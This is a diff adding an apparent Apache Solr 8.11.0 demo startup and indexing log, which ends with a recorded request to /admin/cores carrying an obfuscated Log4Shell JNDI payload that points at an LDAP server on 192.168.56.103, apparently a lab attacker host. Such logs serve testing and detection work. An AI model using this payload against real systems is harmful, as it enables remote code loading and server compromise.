@@ -1,0 +1,117 @@
+neither jattach nor jstack in /usr/lib/jvm/java-8-openjdk-amd64/jre could be found, so no thread dumps are possible. Continuing.
+Warning: Available entropy is low. As a result, use of the UUIDField, SSL, or any other features that require
+RNG might not work properly. To check for the amount of available entropy, use 'cat /proc/sys/kernel/random/entropy_avail'.
+
+NOTE: Please install lsof as this script needs it to determine if Solr is listening on port 8983.
+
+Started Solr server on port 8983 (pid=70). Happy searching!
+
+Creating demo
+neither jattach nor jstack in /usr/lib/jvm/java-8-openjdk-amd64/jre could be found, so no thread dumps are possible. Continuing.
+WARNING: Using _default configset with data driven schema functionality. NOT RECOMMENDED for production use.
+         To turn off: bin/solr config -c demo -p 8983 -action set-user-property -property update.autoCreateFields -value false
+
+Created new core 'demo'
+Created demo
+Loading example data
+/usr/lib/jvm/java-8-openjdk-amd64/jre/bin/java -classpath /opt/solr/dist/solr-core-8.11.0.jar -Dauto=yes -Dcommit=no -Dc=demo -Ddata=files org.apache.solr.util.SimplePostTool example/exampledocs/gb18030-example.xml example/exampledocs/hd.xml example/exampledocs/ipod_other.xml example/exampledocs/ipod_video.xml example/exampledocs/manufacturers.xml example/exampledocs/mem.xml example/exampledocs/money.xml example/exampledocs/monitor.xml example/exampledocs/monitor2.xml example/exampledocs/mp500.xml example/exampledocs/sd500.xml example/exampledocs/solr.xml example/exampledocs/utf8-example.xml example/exampledocs/vidcard.xml
+SimplePostTool version 5.0.0
+Posting files to [base] url http://localhost:8983/solr/demo/update...
+Entering auto mode. File endings considered are xml,json,jsonl,csv,pdf,doc,docx,ppt,pptx,xls,xlsx,odt,odp,ods,ott,otp,ots,rtf,htm,html,txt,log
+POSTing file gb18030-example.xml (application/xml) to [base]
+POSTing file hd.xml (application/xml) to [base]
+POSTing file ipod_other.xml (application/xml) to [base]
+POSTing file ipod_video.xml (application/xml) to [base]
+POSTing file manufacturers.xml (application/xml) to [base]
+POSTing file mem.xml (application/xml) to [base]
+POSTing file money.xml (application/xml) to [base]
+POSTing file monitor.xml (application/xml) to [base]
+POSTing file monitor2.xml (application/xml) to [base]
+POSTing file mp500.xml (application/xml) to [base]
+POSTing file sd500.xml (application/xml) to [base]
+POSTing file solr.xml (application/xml) to [base]
+POSTing file utf8-example.xml (application/xml) to [base]
+POSTing file vidcard.xml (application/xml) to [base]
+14 files indexed.
+Time spent: 0:00:00.271
+/usr/lib/jvm/java-8-openjdk-amd64/jre/bin/java -classpath /opt/solr/dist/solr-core-8.11.0.jar -Dauto=yes -Dcommit=no -Dc=demo -Ddata=files org.apache.solr.util.SimplePostTool example/exampledocs/books.json
+SimplePostTool version 5.0.0
+Posting files to [base] url http://localhost:8983/solr/demo/update...
+Entering auto mode. File endings considered are xml,json,jsonl,csv,pdf,doc,docx,ppt,pptx,xls,xlsx,odt,odp,ods,ott,otp,ots,rtf,htm,html,txt,log
+POSTing file books.json (application/json) to [base]/json/docs
+1 files indexed.
+Time spent: 0:00:00.040
+/usr/lib/jvm/java-8-openjdk-amd64/jre/bin/java -classpath /opt/solr/dist/solr-core-8.11.0.jar -Dauto=yes -Dcommit=yes -Dc=demo -Ddata=files org.apache.solr.util.SimplePostTool example/exampledocs/books.csv
+SimplePostTool version 5.0.0
+Posting files to [base] url http://localhost:8983/solr/demo/update...
+Entering auto mode. File endings considered are xml,json,jsonl,csv,pdf,doc,docx,ppt,pptx,xls,xlsx,odt,odp,ods,ott,otp,ots,rtf,htm,html,txt,log
+POSTing file books.csv (text/csv) to [base]
+1 files indexed.
+COMMITting Solr index changes to http://localhost:8983/solr/demo/update...
+Time spent: 0:00:00.126
+Loaded example data
+neither jattach nor jstack in /usr/lib/jvm/java-8-openjdk-amd64/jre could be found, so no thread dumps are possible. Continuing.
+Sending stop command to Solr running on port 8983 ... waiting up to 180 seconds to allow Jetty process 70 to stop gracefully.
+neither jattach nor jstack in /usr/lib/jvm/java-8-openjdk-amd64/jre could be found, so no thread dumps are possible. Continuing.
+OpenJDK 64-Bit Server VM warning: Failed to reserve shared memory (errno = 12).
+OpenJDK 64-Bit Server VM warning: Failed to reserve shared memory (errno = 12).
+OpenJDK 64-Bit Server VM warning: Failed to reserve shared memory (errno = 12).
+OpenJDK 64-Bit Server VM warning: Failed to reserve shared memory (errno = 12).
+ [|]   [/]   [-]   [\]      Listening for transport dt_socket at address: 5005
+2026-12-23 06:14:47.285 INFO  (main) [   ] o.e.j.u.log Logging initialized @766ms to org.eclipse.jetty.util.log.Slf4jLog
+2026-12-23 06:14:47.404 INFO  (main) [   ] o.e.j.s.Server jetty-9.4.44.v20210927; built: 2021-09-27T23:02:44.612Z; git: 8da83308eeca865e495e53ef315a249d63ba9332; jvm 1.8.0_102-8u102-b14.1-1~bpo8+1-b14
+2026-12-23 06:14:47.412 INFO  (main) [   ] o.e.j.d.p.ScanningAppProvider Deployment monitor [file:///opt/solr/server/contexts/] at interval 0
+2026-12-23 06:14:47.570 INFO  (main) [   ] o.e.j.w.StandardDescriptorProcessor NO JSP Support for /solr, did not find org.apache.jasper.servlet.JspServlet
+2026-12-23 06:14:47.575 INFO  (main) [   ] o.e.j.s.session DefaultSessionIdManager workerName=node0
+2026-12-23 06:14:47.575 INFO  (main) [   ] o.e.j.s.session No SessionScavenger set, using defaults
+2026-12-23 06:14:47.577 INFO  (main) [   ] o.e.j.s.session node0 Scavenging every 660000ms
+2026-12-23 06:14:47.604 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter Using logger factory org.apache.logging.slf4j.Log4jLoggerFactory
+2026-12-23 06:14:47.606 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter  ___      _       Welcome to Apache Solr™ version 8.11.0
+2026-12-23 06:14:47.606 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter / __| ___| |_ _   Starting in standalone mode on port 8983
+2026-12-23 06:14:47.606 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter \__ \/ _ \ | '_|  Install dir: /opt/solr
+2026-12-23 06:14:47.606 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter |___/\___/_|_|    Start time: 2026-12-23T06:14:47.606Z
+2026-12-23 06:14:47.609 INFO  (main) [   ] o.a.s.c.SolrPaths Using system property solr.solr.home: /opt/solr/server/solr
+2026-12-23 06:14:47.609 INFO  (main) [   ] o.a.s.c.SolrXmlConfig Loading container configuration from /opt/solr/server/solr/solr.xml
+2026-12-23 06:14:47.680 INFO  (main) [   ] o.a.s.c.SolrXmlConfig MBean server found: com.sun.jmx.mbeanserver.JmxMBeanServer@3bd323e9, but no JMX reporters were configured - adding default JMX reporter.
+2026-12-23 06:14:47.889 INFO  (main) [   ] o.a.s.h.c.HttpShardHandlerFactory Host whitelist initialized: WhitelistHostChecker [whitelistHosts=null, whitelistHostCheckingEnabled=true]
+2026-12-23 06:14:47.963 WARN  (main) [   ] o.e.j.u.s.S.config Trusting all certificates configured for Client@572e6fd9[provider=null,keyStore=null,trustStore=null]
+2026-12-23 06:14:47.963 WARN  (main) [   ] o.e.j.u.s.S.config No Client EndPointIdentificationAlgorithm configured for Client@572e6fd9[provider=null,keyStore=null,trustStore=null]
+2026-12-23 06:14:48.047 WARN  (main) [   ] o.e.j.u.s.S.config Trusting all certificates configured for Client@2e6f610d[provider=null,keyStore=null,trustStore=null]
+2026-12-23 06:14:48.047 WARN  (main) [   ] o.e.j.u.s.S.config No Client EndPointIdentificationAlgorithm configured for Client@2e6f610d[provider=null,keyStore=null,trustStore=null]
+2026-12-23 06:14:48.073 WARN  (main) [   ] o.a.s.c.CoreContainer Not all security plugins configured!  authentication=disabled authorization=disabled.  Solr is only as secure as you make it. Consider configuring authentication/authorization before exposing Solr to users internal or external.  See https://s.apache.org/solrsecurity for more info
+2026-12-23 06:14:48.147 INFO  (main) [   ] o.a.s.c.TransientSolrCoreCacheDefault Allocating transient core cache for max 2147483647 cores with initial capacity of 1024
+2026-12-23 06:14:48.151 INFO  (main) [   ] o.a.s.h.a.MetricsHistoryHandler No .system collection, keeping metrics history in memory.
+2026-12-23 06:14:48.180 INFO  (main) [   ] o.a.s.m.r.SolrJmxReporter JMX monitoring for 'solr.node' (registry 'solr.node') enabled at server: com.sun.jmx.mbeanserver.JmxMBeanServer@3bd323e9
+2026-12-23 06:14:48.181 INFO  (main) [   ] o.a.s.m.r.SolrJmxReporter JMX monitoring for 'solr.jvm' (registry 'solr.jvm') enabled at server: com.sun.jmx.mbeanserver.JmxMBeanServer@3bd323e9
+2026-12-23 06:14:48.181 INFO  (main) [   ] o.a.s.m.r.SolrJmxReporter JMX monitoring for 'solr.jetty' (registry 'solr.jetty') enabled at server: com.sun.jmx.mbeanserver.JmxMBeanServer@3bd323e9
+2026-12-23 06:14:48.199 INFO  (main) [   ] o.a.s.c.CorePropertiesLocator Found 1 core definitions underneath /opt/solr/server/solr
+2026-12-23 06:14:48.200 INFO  (main) [   ] o.a.s.c.CorePropertiesLocator Cores are: [demo]
+2026-12-23 06:14:48.217 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.c.SolrConfig Using Lucene MatchVersion: 8.11.0
+2026-12-23 06:14:48.231 INFO  (main) [   ] o.e.j.s.h.ContextHandler Started o.e.j.w.WebAppContext@30ea8c23{/solr,file:///opt/solr/server/solr-webapp/webapp/,AVAILABLE}{/opt/solr/server/solr-webapp/webapp}
+2026-12-23 06:14:48.231 WARN  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.c.SolrConfig solrconfig.xml: <jmx> is no longer supported, use solr.xml:/metrics/reporter section instead
+2026-12-23 06:14:48.260 INFO  (main) [   ] o.e.j.s.AbstractConnector Started ServerConnector@14c01636{HTTP/1.1, (http/1.1, h2c)}{0.0.0.0:8983}
+2026-12-23 06:14:48.260 INFO  (main) [   ] o.e.j.s.Server Started @1742ms
+2026-12-23 06:14:48.300 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.s.IndexSchema Schema name=default-config
+2026-12-23 06:14:48.411 WARN  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.s.AbstractSpatialPrefixTreeFieldType FieldType SpatialRecursivePrefixTreeFieldType does not allow omitNorms to be specified in schema, hardcoded behavior is omitNorms=true
+2026-12-23 06:14:48.411 WARN  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.s.AbstractSpatialPrefixTreeFieldType FieldType SpatialRecursivePrefixTreeFieldType does not allow omitTermFreqAndPositions to be specified in schema, hardcoded behavior is omitTermFreqAndPositions=true
+2026-12-23 06:14:48.411 WARN  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.s.AbstractSpatialPrefixTreeFieldType FieldType SpatialRecursivePrefixTreeFieldType does not allow termOffsets to be specified in schema, hardcoded behavior is termOffsets=false
+2026-12-23 06:14:48.411 WARN  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.s.AbstractSpatialPrefixTreeFieldType FieldType SpatialRecursivePrefixTreeFieldType does not allow termPositions to be specified in schema, hardcoded behavior is termPositions=false
+2026-12-23 06:14:48.411 WARN  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.s.AbstractSpatialPrefixTreeFieldType FieldType SpatialRecursivePrefixTreeFieldType does not allow omitPositions to be specified in schema, hardcoded behavior is omitPositions=true
+2026-12-23 06:14:48.485 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.s.IndexSchema Loaded schema default-config/1.6 with uniqueid field id
+2026-12-23 06:14:48.501 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.c.CoreContainer Creating SolrCore 'demo' using configuration from instancedir /opt/solr/server/solr/demo, trusted=true
+2026-12-23 06:14:48.514 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.m.r.SolrJmxReporter JMX monitoring for 'solr.core.demo' (registry 'solr.core.demo') enabled at server: com.sun.jmx.mbeanserver.JmxMBeanServer@3bd323e9
+2026-12-23 06:14:48.521 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.c.SolrCore [[demo] ] Opening new SolrCore at [/opt/solr/server/solr/demo], dataDir=[/opt/solr/server/solr/demo/data/]
+2026-12-23 06:14:48.737 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.u.UpdateHandler Using UpdateLog implementation: org.apache.solr.update.UpdateLog
+2026-12-23 06:14:48.737 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.u.UpdateLog Initializing UpdateLog: dataDir= defaultSyncLevel=FLUSH numRecordsToKeep=100 maxNumLogsToKeep=10 numVersionBuckets=65536
+2026-12-23 06:14:48.745 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.u.CommitTracker Hard AutoCommit: if uncommitted for 15000ms; 
+2026-12-23 06:14:48.745 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.u.CommitTracker Soft AutoCommit: disabled
+2026-12-23 06:14:48.831 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.r.ManagedResourceStorage File-based storage initialized to use dir: /opt/solr/server/solr/demo/conf
+2026-12-23 06:14:48.836 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.h.c.SpellCheckComponent Initializing spell checkers
+2026-12-23 06:14:48.839 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.s.DirectSolrSpellChecker init: {name=default,field=_text_,classname=solr.DirectSolrSpellChecker,distanceMeasure=internal,accuracy=0.5,maxQueryFrequency=0.01,maxEdits=2,minPrefix=1,maxInspections=5,minQueryLength=4}
+2026-12-23 06:14:48.843 INFO  (coreLoadExecutor-13-thread-1) [   x:demo] o.a.s.h.ReplicationHandler Commits will be reserved for 10000 ms
+2026-12-23 06:14:48.851 INFO  (searcherExecutor-15-thread-1-processing-x:demo) [   x:demo] o.a.s.c.QuerySenderListener QuerySenderListener done.
+2026-12-23 06:14:48.851 INFO  (searcherExecutor-15-thread-1-processing-x:demo) [   x:demo] o.a.s.h.c.SpellCheckComponent Loading spell index for spellchecker: default
+2026-12-23 06:14:48.854 INFO  (searcherExecutor-15-thread-1-processing-x:demo) [   x:demo] o.a.s.c.SolrCore [demo]  Registered new searcher autowarm time: 0 ms
+2026-12-23 06:15:15.404 ERROR (qtp1341404543-28) [   ] o.a.s.h.RequestHandlerBase org.apache.solr.common.SolrException: Unsupported operation: ${${lower:j}ndi:ldap://192.168.56.103:1389/a} => org.apache.solr.common.SolrException: Unsupported operation: ${${lower:j}ndi:ldap://192.168.56.103:1389/a}
+org.apache.solr.common.SolrException: Unsupported operation: ${${lower:j}ndi:ldap://192.168.56.103:1389/a}
+2026-12-23 06:15:15.405 INFO  (qtp1341404543-28) [   ] o.a.s.s.HttpSolrCall [admin] webapp=null path=/admin/cores params={action=${${lower:j}ndi:${lower:l}${lower:d}ap://192.168.56.103:1389/a}} status=400 QTime=4
